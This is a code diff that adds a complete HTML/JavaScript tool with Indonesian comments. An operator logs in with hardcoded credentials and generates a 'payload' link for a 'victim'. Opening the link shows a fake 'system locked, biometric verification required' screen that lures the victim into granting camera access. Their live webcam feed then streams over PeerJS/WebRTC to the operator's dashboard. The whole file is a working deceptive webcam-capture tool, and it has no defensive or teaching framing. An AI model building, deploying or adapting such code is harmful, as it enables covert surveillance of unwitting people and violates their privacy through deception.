@@ -1,0 +1,409 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SYS.OVERRIDE // MAXIMUM_FIX</title>
+    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=VT323&display=swap');
+
+        :root {
+            --neon-green: #00ff41;
+            --dark-green: #003b00;
+            --black: #050505;
+            --red-alert: #ff0000;
+        }
+
+        * { box-sizing: border-box; user-select: none; }
+
+        body {
+            background-color: var(--black);
+            color: var(--neon-green);
+            font-family: 'VT323', monospace;
+            margin: 0;
+            height: 100vh;
+            overflow: hidden;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+        }
+
+        /* Matrix Rain Background */
+        #matrix-bg {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            z-index: 0; opacity: 0.2; pointer-events: none;
+        }
+
+        /* Scanline Overlay */
+        .scanlines {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: linear-gradient(to bottom, rgba(255,255,255,0), rgba(255,255,255,0) 50%, rgba(0,0,0,0.2) 50%, rgba(0,0,0,0.2));
+            background-size: 100% 4px; z-index: 100; pointer-events: none;
+        }
+
+        .container { position: relative; z-index: 10; width: 100%; height: 100%; display: flex; justify-content: center; align-items: center; }
+
+        /* --- LOGIN SCREEN --- */
+        #login-box {
+            background: rgba(0, 20, 0, 0.95);
+            border: 2px solid var(--neon-green);
+            padding: 40px;
+            width: 400px;
+            box-shadow: 0 0 25px var(--neon-green), inset 0 0 20px var(--dark-green);
+            text-align: center;
+        }
+
+        h1 { margin: 0 0 20px 0; font-size: 36px; text-shadow: 0 0 10px var(--neon-green); text-transform: uppercase; }
+
+        input {
+            width: 100%; background: #000; border: 1px solid var(--dark-green);
+            color: var(--neon-green); padding: 15px; margin-bottom: 15px;
+            font-family: 'VT323', monospace; font-size: 22px; outline: none; text-transform: uppercase;
+        }
+
+        input:focus { border-color: var(--neon-green); box-shadow: 0 0 10px var(--neon-green); }
+
+        button {
+            width: 100%; background: var(--dark-green); color: var(--neon-green);
+            border: 1px solid var(--neon-green); padding: 15px;
+            font-family: 'VT323', monospace; font-size: 24px; cursor: pointer;
+            text-transform: uppercase; transition: 0.3s; font-weight: bold;
+        }
+
+        button:hover { background: var(--neon-green); color: #000; box-shadow: 0 0 20px var(--neon-green); }
+
+        .error { color: var(--red-alert); font-size: 22px; margin-top: 10px; display: none; animation: blink 0.5s infinite; }
+
+        /* --- DASHBOARD ADMIN --- */
+        #dashboard {
+            display: none;
+            width: 95%; height: 90%;
+            border: 1px solid var(--neon-green);
+            display: grid;
+            grid-template-columns: 320px 1fr;
+            grid-template-rows: 60px 1fr;
+            background: rgba(0, 10, 0, 0.9);
+        }
+
+        header {
+            grid-column: 1 / -1; border-bottom: 1px solid var(--neon-green);
+            display: flex; align-items: center; justify-content: space-between;
+            padding: 0 20px; background: rgba(0, 50, 0, 0.5);
+        }
+
+        .logo { font-size: 30px; letter-spacing: 3px; }
+        .clock { font-size: 26px; }
+
+        aside {
+            border-right: 1px solid var(--neon-green); padding: 20px;
+            display: flex; flex-direction: column; gap: 20px;
+        }
+
+        .panel {
+            border: 1px dashed var(--dark-green); padding: 10px;
+            background: rgba(0,0,0,0.5);
+        }
+
+        .panel h3 { margin: 0 0 10px 0; border-bottom: 1px solid var(--neon-green); padding-bottom: 5px; font-size: 20px; }
+
+        #payload-link {
+            word-break: break-all; height: 70px; overflow-y: auto;
+            color: #fff; background: #000; padding: 8px; font-size: 16px;
+            border: 1px solid #333;
+        }
+
+        #logs { height: 150px; overflow-y: auto; font-size: 16px; color: #ccc; }
+
+        main {
+            position: relative; background: #000; display: flex;
+            justify-content: center; align-items: center; overflow: hidden;
+        }
+
+        #remote-video {
+            width: 100%; height: 100%; object-fit: cover; display: none;
+            filter: contrast(1.2) brightness(1.1) sepia(100%) hue-rotate(50deg) saturate(300%); /* Efek Hijau Kental */
+        }
+
+        .overlay-ui {
+            position: absolute; color: var(--neon-green); pointer-events: none;
+            font-size: 22px; text-shadow: 0 0 5px var(--neon-green);
+            z-index: 5;
+        }
+        
+        .tl { top: 20px; left: 20px; } .tr { top: 20px; right: 20px; text-align: right; }
+        .bl { bottom: 20px; left: 20px; } .br { bottom: 20px; right: 20px; text-align: right; }
+
+        .target-reticle {
+            position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
+            width: 250px; height: 250px; border: 1px solid var(--neon-green);
+            border-radius: 50%;
+        }
+        .target-reticle::after {
+            content: ''; position: absolute; top: 50%; left: 50%;
+            width: 6px; height: 6px; background: var(--red-alert);
+            transform: translate(-50%, -50%); box-shadow: 0 0 10px var(--red-alert);
+        }
+
+        /* --- HALAMAN JEBAKAN TARGET --- */
+        #trap-screen {
+            display: none; width: 100%; height: 100%; background: var(--red-alert);
+            color: black; font-family: 'VT323', monospace;
+            display: flex; align-items: center; justify-content: center;
+            flex-direction: column; z-index: 200; position: absolute; top: 0; left: 0;
+        }
+
+        .trap-box {
+            background: black; color: var(--red-alert); padding: 40px;
+            border: 5px solid var(--red-alert); box-shadow: 0 0 50px var(--red-alert);
+            text-align: center; animation: shake 0.5s infinite;
+        }
+
+        @keyframes blink { 50% { opacity: 0; } }
+        @keyframes shake { 0% { transform: translate(1px, 1px); } 25% { transform: translate(-1px, -1px); } 50% { transform: translate(-1px, 1px); } 75% { transform: translate(1px, -1px); } 100% { transform: translate(1px, 1px); } }
+
+    </style>
+</head>
+<body>
+
+    <canvas id="matrix-bg"></canvas>
+    <div class="scanlines"></div>
+
+    <!-- Audio Effect -->
+    <audio id="snd-alert" src="https://assets.mixkit.co/active_storage/sfx/2869/2869-preview.mp3"></audio>
+
+    <div class="container">
+        
+        <!-- 1. LOGIN -->
+        <div id="login-box">
+            <h1>System Override</h1>
+            <input type="text" id="user" placeholder="USERNAME" autocomplete="off">
+            <input type="password" id="pass" placeholder="ACCESS PIN">
+            <button onclick="login()">INITIALIZE</button>
+            <div class="error" id="err-msg">ACCESS DENIED</div>
+        </div>
+
+        <!-- 2. DASHBOARD -->
+        <div id="dashboard" style="display:none;">
+            <header>
+                <div class="logo">ADMINJFX [ROOT]</div>
+                <div class="clock" id="clock">00:00:00</div>
+            </header>
+
+            <aside>
+                <div class="panel">
+                    <h3>PAYLOAD URL</h3>
+                    <div id="payload-link">CONNECTING...</div>
+                    <button onclick="copyLink()" style="margin-top:5px; font-size:18px;">COPY LINK</button>
+                </div>
+
+                <div class="panel">
+                    <h3>STATUS</h3>
+                    <div id="conn-status" style="color:yellow;">OFFLINE</div>
+                </div>
+
+                <div class="panel" style="flex:1;">
+                    <h3>SYSTEM LOGS</h3>
+                    <div id="logs"></div>
+                </div>
+            </aside>
+
+            <main>
+                <div class="overlay-ui tl">CAM_FEED_01</div>
+                <div class="overlay-ui tr">REC: <span style="color:red">●</span> LIVE</div>
+                <div class="overlay-ui bl">LATENCY: --ms</div>
+                <div class="overlay-ui br">STUN: ACTIVE</div>
+                
+                <div class="target-reticle"></div>
+                <div id="nosignal" style="position:absolute; font-size:30px; animation:blink 1s infinite;">WAITING FOR SIGNAL...</div>
+
+                <video id="remote-video" autoplay playsinline></video>
+            </main>
+        </div>
+
+        <!-- 3. HALAMAN KORBAN -->
+        <div id="trap-screen" style="display:none;">
+            <div class="trap-box">
+                <h1>⚠ SYSTEM LOCKED ⚠</h1>
+                <p>SECURITY PROTOCOL ACTIVATED.</p>
+                <p>BIOMETRIC VERIFICATION REQUIRED.</p>
+                <button onclick="victimStart()" style="background:var(--red-alert); color:black; margin-top:20px;">UNLOCK CAMERA</button>
+            </div>
+        </div>
+
+    </div>
+
+    <script>
+        // --- MATRIX EFFECT ---
+        const canvas = document.getElementById('matrix-bg');
+        const ctx = canvas.getContext('2d');
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+        const letters = '010101SYSTEMOVERRIDEHACKER';
+        const fontSize = 14;
+        const columns = canvas.width / fontSize;
+        const drops = Array(Math.floor(columns)).fill(1);
+        function drawMatrix() {
+            ctx.fillStyle = 'rgba(0, 0, 0, 0.05)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            ctx.fillStyle = '#0F0';
+            ctx.font = fontSize + 'px monospace';
+            for(let i = 0; i < drops.length; i++) {
+                const text = letters.charAt(Math.floor(Math.random() * letters.length));
+                ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+                if(drops[i] * fontSize > canvas.height && Math.random() > 0.975) drops[i] = 0;
+                drops[i]++;
+            }
+        }
+        setInterval(drawMatrix, 33);
+
+        // --- CLOCK ---
+        setInterval(() => { document.getElementById('clock').innerText = new Date().toLocaleTimeString('en-GB'); }, 1000);
+
+        // --- LOGIN ---
+        const ADMIN_U = "Adminjfx";
+        const ADMIN_P = "159357";
+
+        function login() {
+            const u = document.getElementById('user').value;
+            const p = document.getElementById('pass').value;
+            if (u === ADMIN_U && p === ADMIN_P) {
+                document.getElementById('login-box').style.display = 'none';
+                document.getElementById('dashboard').style.display = 'grid';
+                log("SYSTEM INITIALIZED. WELCOME ADMIN.");
+                initPeer();
+            } else {
+                document.getElementById('err-msg').style.display = 'block';
+                document.getElementById('snd-alert').play();
+                log("LOGIN FAILED.");
+            }
+        }
+
+        function log(msg) {
+            const logs = document.getElementById('logs');
+            logs.innerHTML += `[${new Date().toLocaleTimeString('en-GB')}] ${msg}<br>`;
+            logs.scrollTop = logs.scrollHeight;
+        }
+
+        // --- CORE PEERJS (REVISED WITH STUN SERVERS) ---
+        let peer;
+        let currCall;
+
+        function initPeer() {
+            log("CONNECTING TO SIGNALLING SERVER...");
+            
+            // REVISISI UTAMA: Kita tambahkan STUN Server Google & Twilio
+            peer = new Peer(null, {
+                debug: 2, 
+                config: {
+                    iceServers: [
+                        { urls: 'stun:stun.l.google.com:19302' },
+                        { urls: 'stun:stun1.l.google.com:19302' },
+                        { urls: 'stun:global.stun.twilio.com:3478' }
+                    ]
+                }
+            });
+
+            peer.on('open', (id) => {
+                log("ID GENERATED: " + id);
+                const baseUrl = window.location.href.split('?')[0];
+                const trapLink = `${baseUrl}?victim=${id}`;
+                document.getElementById('payload-link').innerText = trapLink;
+            });
+
+            peer.on('call', (call) => {
+                log("INCOMING CONNECTION...");
+                document.getElementById('snd-alert').play();
+                call.answer();
+                currCall = call;
+
+                call.on('stream', (remoteStream) => {
+                    const vid = document.getElementById('remote-video');
+                    const noSig = document.getElementById('nosignal');
+                    vid.srcObject = remoteStream;
+                    vid.style.display = 'block';
+                    noSig.style.display = 'none';
+                    document.getElementById('conn-status').innerText = "CONNECTED // LIVE";
+                    document.getElementById('conn-status').style.color = "#0f0";
+                    log("VIDEO FEED ESTABLISHED.");
+                });
+
+                call.on('close', () => {
+                    log("CONNECTION CLOSED.");
+                    location.reload();
+                });
+                
+                // Deteksi Error Koneksi
+                call.on('error', (err) => {
+                    log("CONNECTION ERROR: " + err);
+                    alert("Koneksi terputus. Pastikan internet stabil.");
+                });
+            });
+
+            peer.on('error', (err) => {
+                log("PEER ERROR: " + err.type);
+                if(err.type === 'peer-unavailable') {
+                    log("Target ID tidak ditemukan/Offline.");
+                } else if (err.type === 'network') {
+                    log("JARINGAN DIBLOKIR. Gunakan Hotspot atau VPS.");
+                }
+            });
+        }
+
+        function copyLink() {
+            const txt = document.getElementById('payload-link').innerText;
+            navigator.clipboard.writeText(txt);
+            alert("LINK DISALIN!");
+            log("Payload link copied.");
+        }
+
+        // --- VICTIM LOGIC ---
+        const urlParams = new URLSearchParams(window.location.search);
+        const victimId = urlParams.get('victim');
+
+        if (victimId) {
+            document.getElementById('login-box').style.display = 'none';
+            document.getElementById('dashboard').style.display = 'none';
+            document.getElementById('trap-screen').style.display = 'flex';
+
+            async function victimStart() {
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+                    
+                    // Gunakan konfigurasi STUN yang sama di sisi victim
+                    const vPeer = new Peer(null, {
+                        config: {
+                            iceServers: [
+                                { urls: 'stun:stun.l.google.com:19302' },
+                                { urls: 'stun:global.stun.twilio.com:3478' }
+                            ]
+                        }
+                    });
+
+                    vPeer.on('open', (id) => {
+                        const call = vPeer.call(victimId, stream);
+                        
+                        // Tampilkan ke korban
+                        const vVid = document.createElement('video');
+                        vVid.srcObject = stream;
+                        vVid.autoplay = true;
+                        vVid.muted = true;
+                        vVid.style = "position:fixed; top:0; left:0; width:100%; height:100%; object-fit:cover; z-index:999; filter: grayscale(100%);";
+                        document.body.appendChild(vVid);
+
+                        const ov = document.createElement('div');
+                        ov.style = "position:fixed; top:50%; left:50%; transform:translate(-50%,-50%); color:red; font-size:40px; font-weight:bold; border:5px solid red; padding:20px; background:black; z-index:1000; white-space:nowrap; text-shadow:0 0 10px red;";
+                        ov.innerText = "FACE ID DETECTED";
+                        document.body.appendChild(ov);
+
+                        document.getElementById('trap-screen').style.display = 'none';
+                    });
+                } catch (e) {
+                    alert("KAMERA DITOLAK!");
+                }
+            }
+        }
+    </script>
+</body>
+</html>
